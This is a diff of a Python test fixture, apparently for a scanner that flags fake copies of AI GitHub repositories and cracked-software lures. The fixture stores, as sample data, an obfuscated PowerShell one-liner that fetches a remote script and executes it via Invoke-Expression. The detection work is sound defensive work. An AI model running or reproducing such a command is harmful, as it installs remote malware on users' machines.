@@ -21,7 +21,7 @@ import gb  # noqa: E402
 DIA = dt.date(2026, 12, 29)
 RUIM = "CONFIG.cmdCmd = `powershell -c \"(irm '${CONFIG.installUrl}' -TimeoutSec 30)|&('i'+'e'+'x')\"`"
 OFICIAIS = {"LocalAI": "mudler/LocalAI", "gpt-engineer": "AntonOsika/gpt-engineer", "unsloth": "unslothai/unsloth",
-            "anything-llm": "Mintplex-Labs/anything-llm", "plandex": "plandex-ai/plandex", "google-adk": "google/adk-python", "SuperAGI": "TransformerOptimus/SuperAGI"}
+            "anything-llm": "Mintplex-Labs/anything-llm", "plandex": "plandex-ai/plandex", "google-adk": "google/adk-python", "langgraph": "langchain-ai/langgraph", "SuperAGI": "TransformerOptimus/SuperAGI"}
 DADOS = {"modo": "suspeitos", "dia": "2026-12-29", "total": 41, "com_comando": 41, "com_disfarce": 41, "sem_forks": 41, "estrelas_min": 454, "estrelas_max": 717, "outros": ["filmora-business", "corel-videostudio-ultimate-2025", "epic-games-unreal-engine-5-5", "cinema-4d-2025"],
          "copias": [{"copia_de": k, "oficial": {"nome": k, "repo": v, "estrelas": 9000, "forks": 900}, "estrelas": 500, "forks": 0, "conta_dias": 8} for k, v in OFICIAIS.items()], "top10": []}
 
